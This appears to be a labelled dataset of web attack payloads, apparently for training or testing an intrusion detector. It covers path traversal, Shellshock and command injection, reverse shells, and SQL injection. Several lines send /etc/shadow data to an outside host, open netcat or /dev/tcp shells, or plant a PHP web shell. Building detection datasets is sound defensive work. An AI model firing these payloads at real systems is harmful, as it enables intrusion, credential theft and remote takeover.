+{"value": "../../../../../../../../../var/www/html/index.html", "family": "path", "where": "query", "group": "path../../../../../../../../../var/www/html/"}
+{"value": "%2fetc%2fshadow", "family": "path", "where": "query", "group": "path/etc/shadow"}
+{"value": "%252e%252e%255c%252e%252e%255c%252e%252e%255c%252e%252e%255c%252e%252e%255c%252e%252e%255c%252e%252e%255c%252e%252e%255c%7bFILE%7d", "family": "path", "where": "query", "group": "path\\..\\..\\..\\..\\..\\..\\..\\{file}"}
+{"value": "%252e%252e%5c%252e%252e%5c%252e%252e%5c%252e%252e%5c%252e%252e%5c%252e%252e%5c%252e%252e%5c%252e%252e%5c%7bFILE%7d", "family": "path", "where": "query", "group": "path\\..\\..\\..\\..\\..\\..\\..\\{file}"}
+{"value": "%2e%2e%%35%63%2e%2e%%35%63%2e%2e%%35%63%2e%2e%%35%63%2e%2e%%35%63%2e%2e%%35%63%2e%2e%%35%63%2e%2e%%35%63%7bFILE%7d", "family": "path", "where": "query", "group": "path\\..\\..\\..\\..\\..\\..\\..\\{file}"}
+{"value": "type+C:\\boot.ini:NULL:NULL", "family": "path", "where": "query", "group": "path\\boot.ini:null:null"}
+{"value": "expect://id", "family": "path", "where": "query", "group": "pathexpect://id"}
+{"value": "phar:///var/www/html/archive.phar/test.txt", "family": "path", "where": "query", "group": "pathphar:///var/www/html/archive.phar/test.t"}
+{"value": "php://filter/zlib.deflate/convert.base64-encode/resource=/etc/passwd", "family": "path", "where": "query", "group": "pathphp://filter/zlib.deflate/convert.base0-"}
+{"value": "+curl+https://host70.example/.testing/rce_vuln.txt:NULL:NULL", "family": "shell", "where": "query", "group": "shell curl https://crowdshield.com/.testing/r"}
+{"value": "+wget+http://host70.example/.testing/rce.txt:NULL:NULL", "family": "shell", "where": "query", "group": "shell wget http://crowdshield.com/.testing/rc"}
+{"value": "field:exec:\";+whoami:NULL:NULL", "family": "shell", "where": "query", "group": "shell\"; whoami:null:null"}
+{"value": "field:exec:$(`cat+/etc/passwd`):NULL:NULL", "family": "shell", "where": "query", "group": "shell$(`cat /etc/passwd`):null:null"}
+{"value": "field:exec:$(`curl+https://host70.example/.testing/rce_vuln.txt?req=22jjffjbn`):NULL:NULL", "family": "shell", "where": "query", "group": "shell$(`curl https://crowdshield.com/.testing"}
+{"value": "field:exec:$(`dir`):NULL:NULL", "family": "shell", "where": "query", "group": "shell$(`dir`):null:null"}
+{"value": "field:exec:$(`ls`):NULL:NULL", "family": "shell", "where": "query", "group": "shell$(`ls`):null:null"}
+{"value": "field:exec:$(`wget+https://host70.example/.testing/rce_vuln.txt`):NULL:NULL", "family": "shell", "where": "query", "group": "shell$(`wget https://crowdshield.com/.testing"}
+{"value": "field:exec:$(`whoami`):NULL:NULL", "family": "shell", "where": "query", "group": "shell$(`whoami`):null:null"}
+{"value": "--4e0e7118-I--\ncdm%5fupload%5ffile%5ffield=75afef2aed&%5fwp%5fhttp%5freferer=%2fwp%2dadmin%2fadmin%2ephp%3fpage%3dsp%2dclient%2ddocument%2dmanager%2dfileview%26id%3d1&dlg%2dupload%2dname=shell&dlg%2dupload%2dnotes=&sp%2dcdm%2dcommunity%2dupload=Upload", "family": "shell", "where": "form", "group": "shell&_wp_http_referer=/wp-admin/admin.php?pa"}
+{"value": "field:exec:'+||+whoami:NULL:NULL", "family": "shell", "where": "query", "group": "shell' || whoami:null:null"}
+{"value": "field:exec:()++:;;+/bin/bash+-c+\"curl+http://203.0.113.131/.testing/shellshock.txt?vuln=18?pwd=\\`pwd\\`\":NULL:NULL", "family": "shell", "where": "query", "group": "shell()  :;; /bin/bash -c \"curl http://0.0.0."}
+{"value": "field:exec:()++:;;+/bin/bash+-c+\"curl+http://203.0.113.131/.testing/shellshock.txt?vuln=20?shadow=\\`grep+root+/etc/shadow\\`\":NULL:NULL", "family": "shell", "where": "query", "group": "shell()  :;; /bin/bash -c \"curl http://0.0.0."}
+{"value": "field:exec:()++:;;+/bin/bash+-c+\"sleep+6+", "family": "shell", "where": "query", "group": "shell()  :;; /bin/bash -c \"sleep 0 "}
+{"value": "field:exec:()++:;;+/bin/bash+-c+\"wget+http://203.0.113.131/.testing/shellshock.txt?vuln=21?shadow=\\`grep+root+/etc/shadow\\`\":NULL:NULL", "family": "shell", "where": "query", "group": "shell()  :;; /bin/bash -c \"wget http://0.0.0."}
+{"value": "field:exec:()++:;;+/bin/bash+-c+\"wget+http://203.0.113.131/.testing/shellshock.txt?vuln=23?uname=\\`uname+-a\\`\":NULL:NULL", "family": "shell", "where": "query", "group": "shell()  :;; /bin/bash -c \"wget http://0.0.0."}
+{"value": "field:exec:()++:;;+/bin/bash+-c+\"wget+http://203.0.113.131/.testing/shellshock.txt?vuln=25?shell=\\`nc+-lvvp+1235+-e+/bin/bash\\`\":NULL:NULL", "family": "shell", "where": "query", "group": "shell()  :;; /bin/bash -c \"wget http://0.0.0."}
+{"value": "field:exec:()++:;;+/bin/bash+-c+\"wget+http://203.0.113.131/.testing/shellshock.txt?vuln=27?shell=\\`nc+-lvvp+1237+-e+/bin/bash+", "family": "shell", "where": "query", "group": "shell()  :;; /bin/bash -c \"wget http://0.0.0."}
+{"value": "field:exec:()++:;;+echo+vulnerable+10:NULL:NULL", "family": "shell", "where": "query", "group": "shell()  :;; echo vulnerable 0:null:null"}
+{"value": "field:exec:()++:;;+wget+http://203.0.113.131/.testing/shellshock.txt?vuln=11:NULL:NULL", "family": "shell", "where": "query", "group": "shell()  :;; wget http://0.0.0.0/.testing/she"}
+{"value": "field:exec:a);id:NULL:NULL", "family": "shell", "where": "query", "group": "shell);id:null:null"}
+{"value": "field:exec:a);id;:NULL:NULL", "family": "shell", "where": "query", "group": "shell);id;:null:null"}
+{"value": "field:exec:a)|id;:NULL:NULL", "family": "shell", "where": "query", "group": "shell)|id;:null:null"}
+{"value": "field:exec:;+dir+C:", "family": "shell", "where": "query", "group": "shell; dir c:"}
+{"value": "field:exec:;+dir:NULL:NULL", "family": "shell", "where": "query", "group": "shell; dir:null:null"}
+{"value": "field:exec:;+echo+\"use+Socket;$i=\"192.168.16.151\";$p=443;socket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));if(connect(S,sockaddr_in($p,inet_aton($i))))\">;S\");open(STDERR;\"+>+rev.pl:NULL:NULL", "family": "shell", "where": "query", "group": "shell; echo \"use socket;$i=\"0.0.0.0\";$p=0;soc"}
+{"value": "field:exec:;+echo+\"use+Socket;$i=\"192.168.16.151\";$p=443;socket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));if(connect(S,sockaddr_in($p,inet_aton($i))))\">;S\");open(STDOUT;\"+>+rev.pl:NULL:NULL", "family": "shell", "where": "query", "group": "shell; echo \"use socket;$i=\"0.0.0.0\";$p=0;soc"}
+{"value": "field:exec:;+echo+\"use+Socket;$i=\"192.168.16.151\";$p=443;socket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));if(connect(S,sockaddr_in($p,inet_aton($i))))open(STDIN;\"+>+rev.pl:NULL:NULL", "family": "shell", "where": "query", "group": "shell; echo \"use socket;$i=\"0.0.0.0\";$p=0;soc"}
+{"value": "field:exec:;+ls+-l+/etc/:NULL:NULL", "family": "shell", "where": "query", "group": "shell; ls -l /etc/:null:null"}
+{"value": "field:exec:;+ls+-l+/var/www/*:NULL:NULL", "family": "shell", "where": "query", "group": "shell; ls -l /var/www/*:null:null"}
+{"value": "cd%20/var%20;%20ls%20-lah", "family": "shell", "where": "query", "group": "shell; ls -lah"}
+{"value": "cd%20/var/www%20;%20ls%20-lah", "family": "shell", "where": "query", "group": "shell; ls -lah"}
+{"value": "cd%20/var/www/html%20;%20ls%20-lah", "family": "shell", "where": "query", "group": "shell; ls -lah"}
+{"value": "cd%20/var/www/wordpress%20;%20ls%20-lah", "family": "shell", "where": "query", "group": "shell; ls -lah"}
+{"value": "field:exec:;+ls+-laR+/etc:NULL:NULL", "family": "shell", "where": "query", "group": "shell; ls -lar /etc:null:null"}
+{"value": "field:exec:;+ls+-laR+/var/www:NULL:NULL", "family": "shell", "where": "query", "group": "shell; ls -lar /var/www:null:null"}
+{"value": "field:exec:test*;+ls+-lhtR+/var/www/:NULL:NULL", "family": "shell", "where": "query", "group": "shell; ls -lhtr /var/www/:null:null"}
+{"value": "field:exec:;+nc+-lvvp+4444+-e+/bin/sh;:NULL:NULL", "family": "shell", "where": "query", "group": "shell; nc -lvvp 0 -e /bin/sh;:null:null"}
+{"value": "field:exec:;+netstat+-an:NULL:NULL", "family": "shell", "where": "query", "group": "shell; netstat -an:null:null"}
+{"value": "field:exec:;+perl+-e+'print+\"X\"x16096':NULL:NULL", "family": "shell", "where": "query", "group": "shell; perl -e 'print \"x\"x0':null:null"}
+{"value": "field:exec:;+perl+-e+'print+\"X\"x2048':NULL:NULL", "family": "shell", "where": "query", "group": "shell; perl -e 'print \"x\"x0':null:null"}
+{"value": "field:exec:;+sleep+10:NULL:NULL", "family": "shell", "where": "query", "group": "shell; sleep 0:null:null"}
+{"value": "field:exec:;+sleep+15:NULL:NULL", "family": "shell", "where": "query", "group": "shell; sleep 0:null:null"}
+{"value": "field:exec:;+uname+-a:NULL:NULL", "family": "shell", "where": "query", "group": "shell; uname -a:null:null"}
+{"value": "field:exec:;+wget+https://host70.example/.testing/rce_vuln.txt:NULL:NULL", "family": "shell", "where": "query", "group": "shell; wget https://crowdshield.com/.testing/"}
+{"value": "field:exec:;+whoami:NULL:NULL", "family": "shell", "where": "query", "group": "shell; whoami:null:null"}
+{"value": "field:exec:nc+-lvvp+4447+-e+/bin/sh;:NULL:NULL", "family": "shell", "where": "query", "group": "shell;:null:null"}
+{"value": "Tab;base64", "family": "shell", "where": "query", "group": "shell;base0"}
+{"value": "data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjbWQnXSk7ZWNobyAnU2hlbGwgZG9uZSAhJzsgPz4=", "family": "shell", "where": "query", "group": "shell;base0,T="}
+{"value": "field:exec:;id:NULL:NULL", "family": "shell", "where": "query", "group": "shell;id:null:null"}
+{"value": "field:exec:;id|:NULL:NULL", "family": "shell", "where": "query", "group": "shell;id|:null:null"}
+{"value": "field:exec:cd+/;ls:NULL:NULL", "family": "shell", "where": "query", "group": "shell;ls:null:null"}
+{"value": "field:exec:rm+/tmp/f;mkfifo+/tmp/f;cat+/tmp/f|/bin/sh+-i+2>", "family": "shell", "where": "query", "group": "shell;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 0>"}
+{"value": "rm%20/tmp/f;mkfifo%20/tmp/f;cat%20/tmp/f|/bin/sh%20-i%202%3E", "family": "shell", "where": "query", "group": "shell;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 0>"}
+{"value": "field:exec:;netstat+-a;:NULL:NULL", "family": "shell", "where": "query", "group": "shell;netstat -a;:null:null"}
+{"value": "field:exec:/bin/sh+-i+5<>+/dev/tcp/192.168.171.129/1337+0<", "family": "shell", "where": "query", "group": "shell<> /dev/tcp/0.0.0.0/0 0<"}
+{"value": "/bin/sh%20-i%20%3E", "family": "shell", "where": "query", "group": "shell>"}
+{"value": "field:exec:/bin/sh+-i+>", "family": "shell", "where": "query", "group": "shell>"}
+{"value": "/bin/sh+-i+>%26+/dev/tcp/192.168.171.129/1337+0>%261", "family": "shell", "where": "query", "group": "shell>& /dev/tcp/0.0.0.0/0 0>&0"}
+{"value": "field:exec:nc+-lvvp+4445+-e+/bin/sh+", "family": "shell", "where": "query", "group": "shellfield:exec:nc -lvvp 0 -e /bin/sh "}
+{"value": "ncat%20192.168.171.129%201337%20-e%20/bin/bash", "family": "shell", "where": "query", "group": "shellncat 0.0.0.0 0 -e /bin/bash"}
+{"value": "ncat%20192.168.171.131%201337%20-e%20/bin/bash", "family": "shell", "where": "query", "group": "shellncat 0.0.0.0 0 -e /bin/bash"}
+{"value": "ncat%20192.168.171.129%201337%20-e%20/bin/sh", "family": "shell", "where": "query", "group": "shellncat 0.0.0.0 0 -e /bin/sh"}
+{"value": "cat%20/var/www/wordpress/wp-config.php%20|%20base64", "family": "shell", "where": "query", "group": "shell| base0"}
+{"value": "field:exec:|+dir+C:\\Documents+and+Settings\\*:NULL:NULL", "family": "shell", "where": "query", "group": "shell| dir c:\\documents and settings\\*:null:n"}
+{"value": "field:exec:|+id:NULL:NULL", "family": "shell", "where": "query", "group": "shell| id:null:null"}
+{"value": "field:exec:|+ifconfig:NULL:NULL", "family": "shell", "where": "query", "group": "shell| ifconfig:null:null"}
+{"value": "field:exec:|+ls+-laR+/etc:NULL:NULL", "family": "shell", "where": "query", "group": "shell| ls -lar /etc:null:null"}
+{"value": "field:exec:|+ls+-laR+/var/www:NULL:NULL", "family": "shell", "where": "query", "group": "shell| ls -lar /var/www:null:null"}
+{"value": "field:exec:|+netstat+-an:NULL:NULL", "family": "shell", "where": "query", "group": "shell| netstat -an:null:null"}
+{"value": "field:exec:|+uname+-a:NULL:NULL", "family": "shell", "where": "query", "group": "shell| uname -a:null:null"}
+{"value": "field:exec:|/bin/ls+-al:NULL:NULL", "family": "shell", "where": "query", "group": "shell|/bin/ls -al:null:null"}
+{"value": "field:exec:nc+-lvvp+4446+-e+/bin/sh|:NULL:NULL", "family": "shell", "where": "query", "group": "shell|:null:null"}
+{"value": "field:exec:a|id:NULL:NULL", "family": "shell", "where": "query", "group": "shell|id:null:null"}
+{"value": "field:exec:|id;:NULL:NULL", "family": "shell", "where": "query", "group": "shell|id;:null:null"}
+{"value": "field:exec:/index.html|id|:NULL:NULL", "family": "shell", "where": "query", "group": "shell|id|:null:null"}
+{"value": "field:exec:a|id|:NULL:NULL", "family": "shell", "where": "query", "group": "shell|id|:null:null"}
+{"value": "field:exec:|id|:NULL:NULL", "family": "shell", "where": "query", "group": "shell|id|:null:null"}
+{"value": "1|ncat%20-u%20192.168.171.129%201337%20%3E/tmp/f", "family": "shell", "where": "query", "group": "shell|ncat -u 0.0.0.0 0 >/tmp/f"}
+{"value": "field:exec:+curl+https://host70.example/.testing/rce_vuln.txt+||`curl+https://host70.example/.testing/rce_vuln.txt`+", "family": "shell", "where": "query", "group": "shell||`curl https://crowdshield.com/.testing"}
+{"value": "-3363%22%20OR%20ELT%281627%3D1708%2C1708%29--%20ffAS", "family": "sql", "where": "query", "group": "sql\" or elt(0=0,0)-- ffas"}
+{"value": "-2033%22%20OR%20MAKE_SET%289188%3D9188%2C8148%29--%20FHUf", "family": "sql", "where": "query", "group": "sql\" or make_set(0=0,0)-- fhuf"}
+{"value": "1%22%20RLIKE%20%28SELECT%20%28CASE%20WHEN%20%285414%3D9624%29%20THEN%201%20ELSE%200x28%20END%29%29%20AND%20%22hTAE%22%3D%22hTAE", "family": "sql", "where": "query", "group": "sql\" rlike (select (case when (0=0) then 0 "}
+{"value": "1%22%29%20AND%207031%3D8547%20AND%20%28%22BzCr%22%3D%22BzCr", "family": "sql", "where": "query", "group": "sql\") and 0=0 and (\"bzcr\"=\"bzcr"}
+{"value": "1%22%29%20AND%20MAKE_SET%283039%3D6003%2C6003%29%20AND%20%28%22IUVK%22%20LIKE%20%22IUVK", "family": "sql", "where": "query", "group": "sql\") and make_set(0=0,0) and (\"iuvk\" like "}
+{"value": "1%22%29%20AS%20iOaB%20WHERE%203439%3D3439%3BSELECT%20%28CASE%20WHEN%20%281352%3D1040%29%20THEN%201352%20ELSE%20CAST%281%20AS%20INT%29%2F%28SELECT%200%20FROM%20DUAL%29%20END%29%20FROM%20DUAL--", "family": "sql", "where": "query", "group": "sql\") as ioab where 0=0;select (case when ("}
+{"value": "1%22%29%20AS%20SThZ%20WHERE%209399%3D9399%20OR%20GTID_SUBSET%28CONCAT%280x716a7a7871%2C%28SELECT%20%28ELT%283185%3D3185%2C1%29%29%29%2C0x716b767071%29%2C3185%29--%20yysy", "family": "sql", "where": "query", "group": "sql\") as sthz where 0=0 or gtid_subset(conc"}
+{"value": "1%22%29%20AS%20VCMe%20WHERE%209260%3D9260%3BCREATE%20OR%20REPLACE%20FUNCTION%20SLEEP%28int%29%20RETURNS%20int%20AS%20%27%2Flib%2Flibc.so.6%27%2C%27sleep%27%20language%20%27C%27%20STRICT%3B%20SELECT%20sleep%285%29--%20WswK", "family": "sql", "where": "query", "group": "sql\") as vcme where 0=0;create or replace f"}
+{"value": "-5920%22%29%20OR%20MAKE_SET%289188%3D9188%2C8148%29%20AND%20%28%22zrzB%22%3D%22zrzB", "family": "sql", "where": "query", "group": "sql\") or make_set(0=0,0) and (\"zrzb\"=\"zrzb"}
+{"value": "1%22%29%29%20AND%204480%3D1694%20AND%20%28%28%22kEkT%22%3D%22kEkT", "family": "sql", "where": "query", "group": "sql\")) and 0=0 and ((\"kekt\"=\"kekt"}
+{"value": "1%22%29%29%20AND%20ELT%283189%3D3189%2C4456%29%20AND%20%28%28%22rwos%22%20LIKE%20%22rwos", "family": "sql", "where": "query", "group": "sql\")) and elt(0=0,0) and ((\"rwos\" like \"rw"}
+{"value": "1%22%29%29%20AS%20rlJF%20WHERE%205745%3D5745%3BSELECT%20PG_SLEEP%285%29--%20Sbov", "family": "sql", "where": "query", "group": "sql\")) as rljf where 0=0;select pg_sleep(0)"}
+{"value": "1%22%29%29%20AS%20wYYW%20WHERE%203254%3D3254%20AND%204689%3D2360%16", "family": "sql", "where": "query", "group": "sql\")) as wyyw where 0=0 and 0=0\u0016"}
+{"value": "-4123%22%29%29%20OR%209439%3D9439%23", "family": "sql", "where": "query", "group": "sql\")) or 0=0#"}
+{"value": "1%22%29%29%29%20AND%205084%3D5681%16", "family": "sql", "where": "query", "group": "sql\"))) and 0=0\u0016"}
+{"value": "1%22%29%29%29%20OR%207268%3D%28char%28113%29%7C%7Cchar%28106%29%7C%7Cchar%28122%29%7C%7Cchar%28120%29%7C%7Cchar%28113%29%7C%7C%28CASE%20WHEN%20%287268%3D7268%29%20THEN%20char%2849%29%20ELSE%20char%2848%29%20END%29%7C%7Cchar%28113%29%7C%7Cchar%28107%29%7C%7Cchar%28118%29%7C%7Cchar%28112%29%7C%7Cchar%28113%29%29%20AND%20%28%28%28%22OQXb%22%3D%22OQXb", "family": "sql", "where": "query", "group": "sql\"))) or 0=(char(0)||char(0)||char(0)||ch"}
+{"value": "-7576%22%29%29%29%20OR%209439%3D9439%23", "family": "sql", "where": "query", "group": "sql\"))) or 0=0#"}
+{"value": "-6445%22%29%29%29%20OR%207212%3D6943--%20jPRn", "family": "sql", "where": "query", "group": "sql\"))) or 0=0-- jprn"}
+{"value": "1%22%29%29%29%3BSELECT%20SLEEP%285%29%23", "family": "sql", "where": "query", "group": "sql\")));select sleep(0)#"}
+{"value": "1%22%29%29%3BSELECT%20COUNT%28%2A%29%20FROM%20ALL_USERS%20T1%2CALL_USERS%20T2%2CALL_USERS%20T3%2CALL_USERS%20T4%2CALL_USERS%20T5%20AND%20%28%28%22lbNw%22%20LIKE%20%22lbNw", "family": "sql", "where": "query", "group": "sql\"));select count(*) from all_users t0,al"}
+{"value": "1%22%29%29%3BWAITFOR%20DELAY%20%270%3A0%3A5%27%20AND%20%28%28%22cIVv%22%3D%22cIVv", "family": "sql", "where": "query", "group": "sql\"));waitfor delay '0:0:0' and ((\"civv\"=\""}
+{"value": "1%22%29%3BSELECT%20COUNT%28%2A%29%20FROM%20ALL_USERS%20T1%2CALL_USERS%20T2%2CALL_USERS%20T3%2CALL_USERS%20T4%2CALL_USERS%20T5%20AND%20%28%22Iafy%22%3D%22Iafy", "family": "sql", "where": "query", "group": "sql\");select count(*) from all_users t0,all"}
+{"value": "1%22%3BSELECT%20PG_SLEEP%285%29%20AND%20%22elTD%22%3D%22elTD", "family": "sql", "where": "query", "group": "sql\";select pg_sleep(0) and \"eltd\"=\"eltd"}
+{"value": "1%22%3D%221%22%3B%28SELECT%20%2A%20FROM%20%28SELECT%28SLEEP%285%29%29%29NQhy%29%20AND%20%221%22%3D%221", "family": "sql", "where": "query", "group": "sql\"=\"0\";(select * from (select(sleep(0)))n"}
+{"value": "1%27%20AND%20%28SELECT%202091%20FROM%20%28SELECT%28SLEEP%281-%28IF%28ORD%28MID%28%28HEX%28IFNULL%28CAST%28HEX%28LOAD_FILE%280x2e2e2f2e2e2f2e2e2f2e2e2f2e2e2f2e2e2f6574632f706173737764%29%29%20AS%20NCHAR%29%2C0x20%29%29%29%2C3%2C1%29%29%3E1%2C0%2C1%29%29%29%29%29teIC%29%20AND%20%27yiMx%27%3D%27yiMx", "family": "sql", "where": "query", "group": "sql' and (select 0 from (select(sleep(0-(if"}
+{"value": "1%27%20AND%20%28SELECT%202167%20FROM%20%28SELECT%28SLEEP%281-%28IF%28ORD%28MID%28%28SELECT%20DISTINCT%28IFNULL%28CAST%28schema_name%20AS%20NCHAR%29%2C0x20%29%29%20FROM%20INFORMATION_SCHEMA.SCHEMATA%20LIMIT%200%2C1%29%2C1%2C1%29%29%3E104%2C0%2C1%29%29%29%29%29jlPb%29%20AND%20%27pNoo%27%3D%27pNoo", "family": "sql", "where": "query", "group": "sql' and (select 0 from (select(sleep(0-(if"}
+{"value": "1%27%20AND%20%28SELECT%204977%20FROM%20%28SELECT%28SLEEP%285-%28IF%2822%3D25%2C0%2C5%29%29%29%29%29QuAs%29%20AND%20%27iCqU%27%3D%27iCqU", "family": "sql", "where": "query", "group": "sql' and (select 0 from (select(sleep(0-(if"}
+{"value": "1%27%20AND%20%28SELECT%207300%20FROM%20%28SELECT%28SLEEP%285-%28IF%2896%3D96%2C0%2C5%29%29%29%29%29syYN%29%20AND%20%27MMxU%27%3D%27MMxU", "family": "sql", "where": "query", "group": "sql' and (select 0 from (select(sleep(0-(if"}
+{"value": "-2703%25%27%20OR%202091%3D1469%16", "family": "sql", "where": "query", "group": "sql' or 0=0\u0016"}
+{"value": "-5456%27%20OR%205809%3D5974%20AND%20%27Jnjv%27%3D%27Jnjv", "family": "sql", "where": "query", "group": "sql' or 0=0 and 'jnjv'='jnjv"}
+{"value": "-5054%25%27%20OR%20ELT%282374%3D5380%2C5380%29%20AND%20%27Twcu%25%27%3D%27Twcu", "family": "sql", "where": "query", "group": "sql' or elt(0=0,0) and 'twcu%'='twcu"}
+{"value": "-1190%27%20WHERE%208703%3D8703%20OR%209855%3DCTXSYS.DRITHSX.SN%289855%2C%28CHR%28113%29%7C%7CCHR%28106%29%7C%7CCHR%28122%29%7C%7CCHR%28120%29%7C%7CCHR%28113%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%289855%3D9855%29%20THEN%201%20ELSE%200%20END%29%20FROM%20DUAL%29%7C%7CCHR%28113%29%7C%7CCHR%28107%29%7C%7CCHR%28118%29%7C%7CCHR%28112%29%7C%7CCHR%28113%29%29%29--%20NyAH", "family": "sql", "where": "query", "group": "sql' where 0=0 or 0=ctxsys.drithsx.sn(0,(ch"}
+{"value": "1%27%29%20AND%206350%3D1789%20AND%20%28%27NgqU%27%20LIKE%20%27NgqU", "family": "sql", "where": "query", "group": "sql') and 0=0 and ('ngqu' like 'ngqu"}
+{"value": "1%27%29%20AND%209263%3D9263--%20FNbr", "family": "sql", "where": "query", "group": "sql') and 0=0-- fnbr"}
+{"value": "-1908%27%29%20OR%201225%3D1225%16", "family": "sql", "where": "query", "group": "sql') or 0=0\u0016"}
+{"value": "-1264%27%29%20OR%204893%3D1460%20AND%20%28%27CfjF%27%20LIKE%20%27CfjF", "family": "sql", "where": "query", "group": "sql') or 0=0 and ('cfjf' like 'cfjf"}
+{"value": "-4555%27%29%20OR%209770%3D5224%20AND%20%28%27jCrm%27%3D%27jCrm", "family": "sql", "where": "query", "group": "sql') or 0=0 and ('jcrm'='jcrm"}
+{"value": "-3564%27%29%20OR%20MAKE_SET%289188%3D9188%2C8148%29%20AND%20%28%27FvFl%27%3D%27FvFl", "family": "sql", "where": "query", "group": "sql') or make_set(0=0,0) and ('fvfl'='fvfl"}
+{"value": "1%27%29%29%20AND%20ELT%283483%3D7450%2C7450%29%20AND%20%28%28%27pRMD%27%20LIKE%20%27pRMD", "family": "sql", "where": "query", "group": "sql')) and elt(0=0,0) and (('prmd' like 'pr"}
+{"value": "1%27%29%29%20AS%20ENHO%20WHERE%202112%3D2112%20AND%205296%3D5296%23", "family": "sql", "where": "query", "group": "sql')) as enho where 0=0 and 0=0#"}
+{"value": "-1236%27%29%29%20AS%20kanz%20WHERE%208476%3D8476%20OR%209855%3DCTXSYS.DRITHSX.SN%289855%2C%28CHR%28113%29%7C%7CCHR%28106%29%7C%7CCHR%28122%29%7C%7CCHR%28120%29%7C%7CCHR%28113%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%289855%3D9855%29%20THEN%201%20ELSE%200%20END%29%20FROM%20DUAL%29%7C%7CCHR%28113%29%7C%7CCHR%28107%29%7C%7CCHR%28118%29%7C%7CCHR%28112%29%7C%7CCHR%28113%29%29%29--%20iJAo", "family": "sql", "where": "query", "group": "sql')) as kanz where 0=0 or 0=ctxsys.driths"}
+{"value": "-7776%27%29%29%20OR%209925%3D9925%20AND%20%28%28%27LPLG%27%3D%27LPLG", "family": "sql", "where": "query", "group": "sql')) or 0=0 and (('lplg'='lplg"}
+{"value": "-4384%27%29%29%29%20OR%20MAKE_SET%289188%3D9188%2C8148%29%20AND%20%28%28%28%27PTVY%27%20LIKE%20%27PTVY", "family": "sql", "where": "query", "group": "sql'))) or make_set(0=0,0) and ((('ptvy' li"}
+{"value": "1%27%29%29%29%3BSELECT%20BENCHMARK%285000000%2CMD5%280x6d78776f%29%29%20AND%20%28%28%28%27TwAv%27%3D%27TwAv", "family": "sql", "where": "query", "group": "sql')));select benchmark(0,md0(T)) and ((('"}
+{"value": "1%27%29%29%29%3BSELECT%20COUNT%28%2A%29%20FROM%20ALL_USERS%20T1%2CALL_USERS%20T2%2CALL_USERS%20T3%2CALL_USERS%20T4%2CALL_USERS%20T5%20AND%20%28%28%28%27ZopJ%27%20LIKE%20%27ZopJ", "family": "sql", "where": "query", "group": "sql')));select count(*) from all_users t0,a"}
+{"value": "1%27%29%29%29%3BWAITFOR%20DELAY%20%270%3A0%3A5%27%20AND%20%28%28%28%27TVNR%27%20LIKE%20%27TVNR", "family": "sql", "where": "query", "group": "sql')));waitfor delay '0:0:0' and ((('tvnr'"}
+{"value": "1%27%29%29%3B%28SELECT%20%2A%20FROM%20%28SELECT%28SLEEP%285%29%29%29NQhy%29%20AND%20%28%28%27xDpi%27%20LIKE%20%27xDpi", "family": "sql", "where": "query", "group": "sql'));(select * from (select(sleep(0)))nqh"}
+{"value": "1%27%29%29%3BSELECT%20DBMS_PIPE.RECEIVE_MESSAGE%28CHR%2879%29%7C%7CCHR%28103%29%7C%7CCHR%2872%29%7C%7CCHR%2886%29%2C5%29%20FROM%20DUAL--", "family": "sql", "where": "query", "group": "sql'));select dbms_pipe.receive_message(chr"}
+{"value": "1%27%29%29%3BSELECT%20SLEEP%285%29%20AND%20%28%28%27upzO%27%3D%27upzO", "family": "sql", "where": "query", "group": "sql'));select sleep(0) and (('upzo'='upzo"}
+{"value": "1%27%29%29%3BWAITFOR%20DELAY%20%270%3A0%3A5%27%20AND%20%28%28%27KlMx%27%3D%27KlMx", "family": "sql", "where": "query", "group": "sql'));waitfor delay '0:0:0' and (('klmx'='"}
+{"value": "1%27%29%3BSELECT%20BENCHMARK%285000000%2CMD5%280x6d78776f%29%29%20AND%20%28%27eVAk%27%3D%27eVAk", "family": "sql", "where": "query", "group": "sql');select benchmark(0,md0(T)) and ('evak"}
+{"value": "1%27%3B%28SELECT%20%2A%20FROM%20%28SELECT%28SLEEP%285%29%29%29NQhy%29--%20wcYN", "family": "sql", "where": "query", "group": "sql';(select * from (select(sleep(0)))nqhy)"}
+{"value": "9357%20AND%201%3D1%20UNION%20ALL%20SELECT%201%2CNULL%2C%27%3Cscript%3Ealert%28%22XSS%22%29%3C%2Fscript%3E%27%2Ctable_name%20FROM%20information_schema.tables%20WHERE%202%3E1--%2F%2A%2A%2F%3B%20EXEC%20xp_cmdshell%28%27cat%20..%2F..%2F..%2Fetc%2Fpasswd%27%29%23", "family": "sql", "where": "query", "group": "sql'<script>alert(\"xss\")</script>',table_na"}
+{"value": "1%27%7C%7C%28SELECT%200x6858786e%20FROM%20DUAL%20WHERE%208795%3D8795%20OR%20UPDATEXML%281653%2CCONCAT%280x2e%2C0x716a7a7871%2C%28SELECT%20%28ELT%281653%3D1653%2C1%29%29%29%2C0x716b767071%29%2C3559%29%29%7C%7C%27", "family": "sql", "where": "query", "group": "sql'||(select T from dual where 0=0 or upda"}
+{"value": "1%27%7C%7C%28SELECT%20char%28110%29%7C%7Cchar%28104%29%7C%7Cchar%2882%29%7C%7Cchar%2883%29%20FROM%20DUAL%20WHERE%204347%3D4347%20OR%207268%3D%28char%28113%29%7C%7Cchar%28106%29%7C%7Cchar%28122%29%7C%7Cchar%28120%29%7C%7Cchar%28113%29%7C%7C%28CASE%20WHEN%20%287268%3D7268%29%20THEN%20char%2849%29%20ELSE%20char%2848%29%20END%29%7C%7Cchar%28113%29%7C%7Cchar%28107%29%7C%7Cchar%28118%29%7C%7Cchar%28112%29%7C%7Cchar%28113%29%29%29%7C%7C%27", "family": "sql", "where": "query", "group": "sql'||(select char(0)||char(0)||char(0)||ch"}
